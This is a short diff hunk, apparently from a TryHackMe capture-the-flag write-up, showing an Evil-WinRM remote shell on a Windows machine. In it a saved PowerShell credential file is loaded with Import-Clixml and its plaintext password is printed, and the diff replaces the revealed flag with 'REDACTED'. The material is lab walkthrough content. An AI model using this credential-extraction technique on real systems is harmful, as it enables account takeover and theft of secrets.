@@ -36,7 +36,7 @@ Progress: 100% : |▓▓▓▓▓▓▓▓▓▒|
 [0;34mInfo: Download successful![0m
 [0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\lvetrova> $Credential = Import-Clixml -Path ".\lvetrova.xml"
 [0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\lvetrova> $Credential.GetNetworkCredential().password
-THM{694362e877adef0d85a92e6d17551fe4}
+THM{REDACTED}
 [0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\lvetrova> exit
 ^C
                                         
